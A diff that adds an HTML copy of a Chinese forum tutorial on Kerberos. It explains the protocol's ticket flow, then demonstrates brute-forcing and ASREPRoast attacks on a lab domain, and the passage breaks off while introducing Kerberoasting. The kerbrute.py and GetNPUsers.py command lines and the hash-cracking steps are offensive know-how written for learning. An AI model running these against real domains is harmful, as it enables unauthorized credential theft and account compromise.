@@ -1,0 +1,578 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>域渗透：Kerberos工作原理、攻击方式</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>域渗透：Kerberos工作原理、攻击方式</h1>
+
+<div class="meta">
+
+作者：楚门
+
+<br>
+
+发布时间：2021-11-08 17:12:20
+
+<br>
+
+浏览：19692
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">域渗透：Kerberos工作原理、攻击方式</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2021-11-08 17:12:20</span>
+<span class="meta_comments"><a href="articles-63319.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-14468.html" title="楚门" rel="author" class="article-meta-data"><i class="fa fa-user"></i>楚门</a></span>
+                        <span class="meta_eyes">19692</span>
+                        <span class="meta_thumbs_up">11</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5">以前自己写过的一些文章，当时是发到了自己的博客和公众号；今天想到还可以发到 tools 来和大家分享，希望如有不对的地方帮忙指点一下，谢谢表哥们<img src="images/smilies/default/bq6.gif" smilieid="430" border="0" alt="">文章分为两部分：原理、攻击方式。</font></p><font size="5"><br>
+</font><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#ff00"><font size="5">第一部分，原理：</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5"><font color="#8b0000"><br>
+</font></font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="6"><font color="#8b0000">1. 什么是 Kerberos？</font></font></strong></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">kerberos&nbsp;&nbsp;是 Active Directory 网络中域帐户的首选身份验证协议（它不能在工作组中使用），它由 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fwindows%2Fwin32%2Fsecauthn%2Fmicrosoft-kerberos" target="_blank"><font color="#4169e1">kerberos&nbsp;&nbsp;SSP</font></a> 实现。Kerberos 的细节在<font color="#4169e1"> </font><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdatatracker.ietf.org%2Fdoc%2Fhtml%2Frfc4120" target="_blank"><font color="#4169e1">RFC 4120</font></a><font color="#4169e1"> </font>中进行了描述，在 Active Directory 中使用的扩展记录在 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fopenspecs%2Fwindows_protocols%2Fms-kile%2F2a32282e-dd48-4ad9-a542-609804b02cc9" target="_blank"><font color="#4169e1">MS-KILE文档</font></a>中。Kerberos 侧重于使用称为“票据”的令牌，它允许根据主体对用户进行身份验证。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#c0c0c0">kerberos&nbsp;&nbsp;SSP：</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"></font></p><div class="wp-caption aligncenter"><font size="5"><a href="https://www.t00ls.com/attachments/month_2111/21110817580a1a01c9aba9794f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110817580a1a01c9aba9794f.png" class="size-full visible animated" width="480px"></a></font></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"><br>
+</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#c0c0c0"><font size="5">RFC4120：</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"></font></p><div class="wp-caption aligncenter"><font size="5"><a href="https://www.t00ls.com/attachments/month_2111/2111081759de84d55ef72d4d7d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081759de84d55ef72d4d7d.png" class="size-full visible animated" width="480px"></a></font></div><font size="5"><br>
+</font><p></p><font size="5"><br>
+</font><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"><font color="#c0c0c0">MS-KILE：</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"></font></p><div class="wp-caption aligncenter"><font size="5"><a href="https://www.t00ls.com/attachments/month_2111/2111081759029ab97691af2b22.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081759029ab97691af2b22.png" class="size-full visible animated" width="480px"></a></font></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5"><font color="#8b0000"><br>
+</font></font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="6"><font color="#8b0000">2. Kerberos 相关</font></font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5"><font color="#8b0000"><br>
+</font></font></strong></p><font size="5"><strong>传输层：</strong><br>
+<br>
+Kerberos 使用 UDP 或 TCP 作为传输协议，以明文形式发送数据；因此，Kerberos 负责提供加密。<br>
+<br>
+</font><ul><li><font size="5">Kerberos 使用的端口是UDP/88和TCP/88，</font></li><li><font face="&amp;quot; "><font size="5">Kerberos 密钥分发中心 (KDC) 在该端口上侦听票证请求。</font></font></li></ul><font size="5"><br>
+<strong>代理：</strong><br>
+<br>
+几个代理一起在Kerberos中提供身份验证：<br>
+<br>
+</font><ul><li><font size="5">希望访问服务的客户端或用户</font></li><li><font size="5"><strong>AP</strong>（Application Server）它提供用户所需的服务</font></li><li><font size="5"><strong>KDC</strong>&nbsp;&nbsp;（Key Distribution Center），是Kerberos的主要服务，负责发行票据，安装在DC（域控制器）上；它由颁发 TGT 的 <strong>AS</strong>（身份验证服务）支持（Key Distribution Center），是Kerberos的主要服务，负责发行票据，安装在DC（域控制器）上；它由颁发 TGT 的 <strong>AS</strong></font></li></ul><font size="5"><br>
+<br>
+<strong>加密密钥：</strong><br>
+<br>
+Kerberos 可以处理一些结构，如票据，许多这些结构都经过加密或签名，以防止被第三方篡改：<br>
+<br>
+<br>
+</font><ul><li><font size="5"><strong>KDC或krbtgt键</strong>，派生自krbtgt帐户NTLM哈希</font></li><li><font size="5">从用户NTLM哈希派生的<strong>用户密钥</strong></font></li><li><font size="5"><strong>服务密钥</strong>，派生自服务所有者的 NTLM 哈希值，服务所有者可以是用户或计算机帐户</font></li><li><font size="5">用户和 KDC 之间协商的<strong>会话密钥</strong></font></li><li><font size="5">在用户和服务之间使用的<strong>服务会话密钥</strong></font></li></ul><font size="5"><br>
+<strong>门票：</strong><br>
+<br>
+Kerberos 处理的主要结构是票据，这些票据交付给用户，以便用户使用它们在 Kerberos 领域中执行一些操作。<br>
+<br>
+<br>
+有2种类型：<br>
+<br>
+</font><ul><li><font size="5">在<strong>TGS</strong>&nbsp;&nbsp;（票据授予服务）是用户可以用它来对服务进行身份验证票据，它使用服务密钥加密</font></li><li><font size="5">该<strong>TGT</strong>&nbsp;&nbsp;（票据授予票据）是提交给KDC以请求TGSS票，它使用 KDC 密钥加密</font></li></ul><font size="5"><br>
+<strong>PAC：</strong><br>
+<br>
+该<strong>PAC</strong>&nbsp;&nbsp;（特权属性证书）是一种包含在几乎所有票据中的结构，该结构包含用户的特权，并且使用KDC密钥进行签名。<br>
+<br>
+服务可以通过与KDC通信来验证PAC（虽然这种情况并不经常发生），PAC验证只检查其签名，而不检查PAC内部的特权是否正确。<br>
+<br>
+此外，客户端可以通过在票据请求的 KERB-PA-PAC-REQUEST 字段中指定 PAC 来避免将 PAC 包含在票据中。<br>
+<br>
+几个用于验证 PAC 和票证数据完整性的<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fopenspecs%2Fwindows_protocols%2Fms-pac%2F6e95edd3-af93-41d4-8303-6c7955297315" target="_blank"><font color="#4169e1">签名</font></a><br>
+<br>
+</font><ul><li><font size="5"><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fopenspecs%2Fwindows_protocols%2Fms-pac%2Fa194aa34-81bd-46a0-a931-2e05b87d1098" target="_blank"><font color="#4169e1">服务器签名</font></a>：使用用于加密票证的相同密钥创建的 PAC 内容签名</font></li><li><font size="5"><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fopenspecs%2Fwindows_protocols%2Fms-pac%2F3122bf00-ea87-4c3f-92a0-91c0a99f5eec" target="_blank"><font color="#4169e1">KDC 签名</font></a>：使用 KDC 密钥创建的服务器签名的签名，可用于检查 PAC 是否由 KDC 创建并防止票据击</font></li><li><font size="5"><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fopenspecs%2Fwindows_protocols%2Fms-pac%2F76c10ef5-de76-44bf-b208-0d8750fc2edd" target="_blank"><font color="#4169e1">票据签名</font></a>：使用 KDC 密钥创建的票据内容的签名，最近引入了此签名以防止<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.netspi.com%2Fblog%2Ftechnical%2Fnetwork-penetration-testing%2Fcve-2020-17049-kerberos-bronze-bit-theory%2F" target="_blank"><font color="#4169e1">青铜位攻击（CVE-2020-17049）</font></a></font></li></ul><br>
+<font style="font-size: 12px"><font color="#c0c0c0">CVE-2020-17049: Kerberos Bronze Bit Attack 原理：</font></font><br>
+<font size="5"><font face="-apple-system, BlinkMacSystemFont "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111091405f212dff2c2b1f830.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111091405f212dff2c2b1f830.png" class="size-full visible animated" width="480px"></a></div></font></font><br>
+<font size="5"><font color="#c0c0c0"><br>
+</font></font><br>
+<font size="5"><font color="#c0c0c0">PAC：</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081805b2f616a5aeaee587.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081805b2f616a5aeaee587.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5"><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><br>
+</font></font></font><br>
+<font size="5"><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">Kerberos 使用不同种类的消息，主要是以下几点：</font></font><br>
+</font><br>
+<ul><li><font size="5"><strong>KRB_AS_REQ</strong>：用于向 KDC 请求 TGT</font></li><li><font size="5"><strong>KRB_AS_REP</strong>：用于通过 KDC 交付 TGT</font></li><li><font size="5"><strong>KRB_TGS_REQ</strong>：用于使用 TGT 向 KDC 请求 TGS</font></li><li><font size="5"><strong>KRB_TGS_REP</strong>：用于通过 KDC 交付 TGS</font></li><li><font size="5"><strong>KRB_AP_REQ</strong>：用于使用 TGS 针对服务对用户进行身份验证</font></li><li><font size="5"><strong>KRB_AP_REP</strong>：（可选）服务用于向用户标识自己</font></li><li><font size="5"><strong>KRB_ERROR</strong>：用于传达错误情况的消息</font></li></ul><font size="5"><br>
+此外，即使它不是 Kerberos 的一部分，而是 NRPC的一部分，AP 也可以选择使用 <strong>KERB_VERIFY_PAC_REQUEST</strong> 消息向 KDC 发送 PAC 的签名，并验证它是否正确。<br>
+<br>
+下面显示了执行身份验证的消息序列摘要：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081816bcfbfc7150dad92a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081816bcfbfc7150dad92a.png" class="size-full visible animated" width="480px"></a></div></font><strong><font size="6"><font color="#8b0000"><br>
+</font></font></strong><br>
+<strong><font size="6"><font color="#8b0000">3. 认证流程：</font></font></strong><font size="5"><br>
+</font><font size="5"><br>
+<strong>KRB_AS_REQ：</strong><br>
+<br>
+首先，用户必须从 KDC 获得一个 TGT。为此，必须发送 KRB_AS_REQ：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081817f9392771f0234df4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081817f9392771f0234df4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+KRB_AS_REQ具有以下字段：<br>
+<br>
+</font><ul><li><font size="5">带有客户端密钥的加密时间戳，用于验证用户身份并防止重放攻击</font></li><li><strong><font size="5">认证用户的用户名</font></strong></li><li><font size="5">与krbtgt帐户关联的服务SPN</font></li><li><font size="5">由用户生成的Nonce</font></li></ul><font size="5"><br>
+</font><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5">注意：加密的时间戳只有在用户需要预认证时才需要，比较常见，除非在用户帐户中设置了 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsupport.microsoft.com%2Fen-us%2Fhelp%2F305144%2Fhow-to-use-the-useraccountcontrol-flags-to-manipulate-user-account-pro" target="_blank">DONT_REQ_PREAUTH</a> 标志。</font></p><font size="5"><br>
+<strong>KRB_AS_REP：</strong><br>
+<br>
+接收到请求后，KDC通过解密时间戳验证用户身份，如果消息是正确的话，那么它会响应一个KRB_AS_REP：&nbsp;&nbsp;<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081819fe3d3a7780e387aa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081819fe3d3a7780e387aa.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+KRB_AS_REP包含以下信息：<br>
+<br>
+</font><ul><li><strong><font size="5">用户名</font></strong></li><li><font size="5"><strong>TGT</strong>，其中包括：<strong>用户名、</strong><strong>会话密钥、</strong>TGT 的有效期、<strong>具有用户权限的</strong><strong>PAC</strong><strong>，由 KDC 签名</strong></font></li><li><font size="5">一些使用用户密钥的<strong>加密数据</strong>，其中包括：<strong>会话密钥、</strong>TGT 的有效期、用户的<strong> <strong>nonce</strong></strong>，以防止重放攻击</font></li></ul><font size="5"><br>
+<br>
+完成后，用户就已经拥有 TGT，可用于请求 TGS，然后访问服务。<br>
+<br>
+<strong>KRB_TGS_REQ：</strong><br>
+<br>
+为了请求 TGS，必须向 KDC 发送 KRB_TGS_REQ 消息：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110818208c34f9f32623d2e9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110818208c34f9f32623d2e9.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+KRB_TGS_REQ包括：<br>
+<br>
+</font><ul><li><font size="5">使用会话密钥<strong>加密的数据</strong>：<strong>用户名、</strong><strong>时间戳</strong></font></li><li><strong><font size="5">TGT</font></strong></li><li><font size="5">请求服务的<strong>SPN</strong></font></li><li><font size="5">用户生成的<strong>Nonce</strong></font></li></ul><font size="5"><br>
+<strong>KRB_TGS_REP</strong><br>
+<br>
+收到KRB_TGS_REQ消息后，KDC 在KRB_TGS_REP内部返回一个 TGS ：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081821a699c3c975bf7292.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081821a699c3c975bf7292.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+KRB_TGS_REP包括：<br>
+<br>
+</font><ul><li><strong><font size="5">用户名</font></strong></li><li><font size="5"><strong>TGS</strong>，其中包含：<strong>服务会话密钥、</strong><strong>用户名、</strong><strong>TGS的</strong><strong>有效期、</strong><strong>具有用户权限的 </strong><strong>PAC</strong><strong>，由 KDC 签名</strong></font></li><li><font size="5">使用会话密钥<strong>加密的数据</strong>：<strong>服务会话密钥、</strong>TGS的<strong>有效期、</strong>用户<strong><strong> <strong>nonce</strong></strong></strong>，防止重放攻击</font></li></ul><font size="5"><strong><br>
+KRB_AP_REQ</strong><br>
+<br>
+最后，如果一切顺利，用户已经拥有了一个有效的 TGS 来与服务交互，为了使用它，用户必须向 AP 发送一条KRB_AP_REQ消息：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110818211eb535eb4ad82fb0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110818211eb535eb4ad82fb0.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+KRB_AP_REQ包括：<br>
+<br>
+</font><ul><li><strong><font size="5">TGS</font></strong></li><li><font size="5">使用服务会话密钥<strong>加密的数据</strong>：</font></li></ul><ul><li><strong><font size="5">用户名</font></strong></li><li><font size="5"><strong>时间戳</strong>，避免重放攻击</font></li></ul><font size="5"><br>
+之后，如果用户权限正确，就可以访问服务。<br>
+<br>
+<br>
+<font color="#ff00">第二部分，攻击方式：------------------------------------------------------------------------------------------------------------------------------</font><font color="#ff00"><br>
+</font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">展示一些针对该协议的攻击</font></font><br>
+<br>
+<br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">目录：</font></font><br>
+<br>
+</font><ul><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">Kerberos 暴力破解</font></font></font></li><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">ASREPRoast</font></font></font></li><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">Kerberoasting</font></font></font></li><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">Pass the key</font></font></font></li><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">Pass the ticket</font></font></font></li><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">银票</font></font></font></li><li><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><font size="5">金票</font></font></font></li></ul><font size="5"><br>
+<br>
+目录的排序是按照执行它们时所需的权限大小来排的。执行 Kerberos 暴力破解时，只需要连接 AD（Active Directory） 的 KDC （ 密钥分发中心 ），而执行最后一项攻击，需要的是域管理员或者类似的权限。<br>
+<br>
+从渗透的角度介绍两种常见的场景：<br>
+<br>
+</font><ul><li><font size="5">Linux <font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">：攻击者在域外的机器（ kali ），和 DC 建立了连接。</font></font></font></li><li><font size="5">Windows <font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">：域中受感染的 Windows 机器。</font></font></font></li></ul><font size="5"><br>
+本文主要用到的工具：<br>
+<br>
+</font><ul><li><a href="https://github.com/SecureAuthCorp/impacket" target="_blank"><font size="5"><font color="#4169e1">Impacket</font></font></a></li><li><a href="https://github.com/gentilkiwi/mimikatz" target="_blank"><font size="5"><font color="#4169e1">Mimikatz</font></font></a></li><li><a href="https://github.com/GhostPack/Rubeus" target="_blank"><font size="5"><font color="#4169e1">Rubeus</font></font></a></li><li><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fsysinternals%2Fdownloads%2Fpsexec" target="_blank"><font size="5"><font color="#4169e1">PsExec</font></font></a></li></ul><br>
+还用到了其他的工具，会在接下来介绍。<br>
+<br>
+<strong><font size="6"><font color="#8b0000">1. Kerberos 暴力破解</font></font></strong><br>
+<br>
+Kerberos 是一种身份验证协议，我们可以对它进行暴力破解。 暴破 Kerberos 和暴破其他身份验证方法相比来说，有很多优点，如下：<font color="#8b0000"><br>
+</font><br>
+<ul><li><font color="#333333"><font size="5">执行攻击不需要用到域帐户，只需连接到 KDC 。</font></font></li><li><font color="#333333"><font size="5">Kerberos 预身份验证的错误不会在 Active Directory 中记录为正常登录失败事件（4625），而是记录在 Kerberos 预身份验证失败的特定日志里（4771）。</font></font></li><li><font color="#333333"><font size="5">Kerberos 在输入账号时就算密码错误，也会提示用户名是否正确，这样的话我们就不必再去枚举用户名了。</font></font></li><li><font color="#333333"><font size="5">在 Kerberos 暴力破解中，还可以在不需要预身份验证的情况下发现用户帐户，这对于执行 ASREPRoast 攻击非常有用。</font></font></li></ul><font size="5"><strong><br>
+Linux</strong></font><br>
+<br>
+<font size="5"><a href="https://github.com/TarlogicSecurity/kerbrute" target="_blank"><font color="#4169e1">kerbrute.py</font></a> 脚本可用于在 Linux 系统上对目标进行暴力破解：<br>
+DC环境：payloads.online 10.1.40.78<br>
+Kerberos 88端口开放：<br>
+<strong><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110818509f7dd3ee3fab25b9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110818509f7dd3ee3fab25b9.png" class="size-full visible animated" width="480px"></a></div></strong><br>
+准备字典：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081850aa95ee32e4a18a70.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081850aa95ee32e4a18a70.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+执行攻击：<br>
+<div id="code0"><pre><code>python3 kerbrute.py -users &lt;用户名文本&gt; -passwords&nbsp;&nbsp;&lt;密码文本&gt; -domain payloads.online -dc-ip 10.1.40.78 -outputfile &lt;文件名&gt;</code></pre></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108185399450725e20c5784.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108185399450725e20c5784.png" class="size-full visible animated" width="480px"></a></div><br>
+可以看到成功爆出了用户密码 *****961。完成后会存储获取到的 TGT 备用，并生成一个保存了用户账号的文件。<br>
+<br>
+<strong><strong>Windows</strong></strong><br>
+kerbrute.py 脚本同样可以在 Windows 上对目标进行爆破，结果同理：<br>
+<div id="code1"><pre><code>python3 kerbrute.py -users use.txt -passwords pws.txt -domain payloads.online -outputfile rul.txt</code></pre></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108185127dac681f6238d51.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108185127dac681f6238d51.png" class="size-full visible animated" width="480px"></a></div><br>
+此攻击用 Rubeus 或者其他的工具也可以实现。</font><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"><br>
+</font></p><strong><font size="6"><font color="#8b0000">2. ASREPRoast</font></font></strong><br>
+<br>
+<font size="5">ASREPRoast 是一种对用户账号进行离线爆破的攻击方式。但是该攻击的利用方式比较有局限性，因为它需要用户账号设置了 "Do not require Kerberos preauthentication( 不需要 kerberos 预身份验证 ) " 才能进行攻击 。（ 而该属性是默认不勾选的 ）</font><br>
+<br>
+<font size="5">因为进行 ASREPRoast 攻击时会寻找不需要 Kerberos 预身份验证的用户，这意味着任何人都可以代表这些用户中的任何一个向 KDC 发送 AS_REQ 请求，并接收 AS_REP 消息，最后一种消息里包含了使用原始用户密钥加密的数据包，原始用户密钥来于自它的密码；最后攻击者就可以对获取到的用户 Hash 加密的 Session Key 进行离线破解，如果破解成功，就能得到该指定用户的密码明文。</font><br>
+<br>
+<font size="5">执行此攻击不需要域帐户，只需连接到 KDC 就行。但如果有域帐户可以用的话，我们就可以使用 LDAP 查询来检索域中那些没有设置 Kerberos 预身份验证的用户，这样我们就不必再去枚举用户名了。</font><br>
+<br>
+<font color="#333333">接下来为了测试，我们先手动勾上。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110818547905e010a7c49ff1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110818547905e010a7c49ff1.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<strong>Linux</strong><br>
+<br>
+<font size="5">这里我们使用脚本</font><a href="https://github.com/SecureAuthCorp/impacket/blob/master/examples/GetNPUsers.py" target="_blank"><font color="#4169e1">GetNPUsers.py</font></a><font size="5">在 kali Linux 上对目标进行攻击。</font><br>
+<br>
+首先根据响应，去查找那些勾选了&nbsp;&nbsp;"Do not require Kerberos preauthentication( 不需要 kerberos 预身份验证 ) " 的域用户，然后将拿到的 hash 存储为文件 hashes.asreproast 。然后打开这个文件，我们可以看到 $ 符号之后的用户名 <a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="d3ababab92ab9383928a9f9c929780fd9c9d9f9a9d96">[email&nbsp;protected]</a> 和：号后面的hash 值：<br>
+<font size="5"><div id="code2"><pre><code>python3 GetNPUsers.py payloads.online/ usersfile use.txt -format hashcat -outputfile hashes.asreproast</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081859343d32c6c8eb759a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081859343d32c6c8eb759a.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081859bff42a7b0a8deb60.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081859bff42a7b0a8deb60.png" class="size-full visible animated" width="480px"></a></div></font><br>
+再用 hashcat 爆破 hash值：<br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110819006fe97fa42e504fbe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110819006fe97fa42e504fbe.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">成功拿到密码：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108190081fcbd18474b179e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108190081fcbd18474b179e.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">用账号密码查看最新密码的修改时间、最后登陆时间、UAC（用户账户控制）等相关信息：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081901b453ae0d9afa7943.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081901b453ae0d9afa7943.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<strong>Windows</strong><br>
+<br>
+<font size="5">在受感染的 windows 上，我们可以使用 Rubeus 来寻找可利用的用户：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108190199aa360b1ca0f77a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108190199aa360b1ca0f77a.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">拿到 hash 后再用 hashcat 去爆破即可。</font><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"><br>
+</font></p><strong><font size="6"><font color="#8b0000">3. Kerberoasting</font></font></strong><br>
+<br>
+<strong>SPN简介：</strong><br>
+<font size="5">通过 </font><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsocial.technet.microsoft.com%2Fwiki%2Fcontents%2Farticles%2F717.service-principal-names-spn-setspn-syntax.aspx" target="_blank"><font color="#4169e1">Microsoft官方文档</font></a><font size="5"> 我们知道，服务主体名称（SPN: Service Principal Names）是服务实例，可以将其理解为一个服务（比如 HTTP、MSSQL）的唯一标识符，服务在加入域中时是自动注册的。</font><br>
+<font size="5">如果在整个林或域中的计算机上安装多个服务实例，则每个实例都必须具有自己的 SPN。如果客户端可能使用多个名称进行身份验证，则给定服务实例可以具有多个 SPN。SPN 始终包含运行服务实例的主机的名称，因此服务实例可以为其主机名称或别名注册 SPN。如果想使用 Kerberos 协议来认证服务，那么必须正确配置 SPN。</font><br>
+<br>
+<strong>SPN 在 kerberos 协议中的作用：</strong><br>
+<font size="5">因为 Kerberos 是一种支持票据身份验证的安全协议，如果客户端计算机身份验证的请求里包含有效的用户凭据和服务主体名称 (SPN)，则 Kerberos 身份验证服务器将授予一个票据以响应该请求。然后客户端计算机使用该票据来访问网络资源，在内部网络中，SPN扫描是通过查询向域控制器执行服务发现的。</font><br>
+<font size="5">这对于红队而言，可以帮助他们识别正在运行重要服务的主机，比如终端、交换机、微软SQL等，并且可以尽量的隐藏他们自身。另外，SPN的识别也是 kerberoasting 攻击的第一步。</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110819151f80504e28b87fd9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110819151f80504e28b87fd9.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<font size="5">当域内某个用户去请求同域内的某个服务资源时，请求会首先被送达 KDS 的 AS 中进行身份认证，认证通过后 AS 会返回一个用用户密码 hash 加密的 TGT 给用户,然后用户再拿着这个 TGT 向 TGS 去请求，TGS 会返回一个用对应服务账号的密码 hash加密过( RC4_HMAC_MD5 )的专门用于访问特定服务的服务票据回来，最后用户只需拿这张服务票据去访问对应的服务资源即可；</font><br>
+<br>
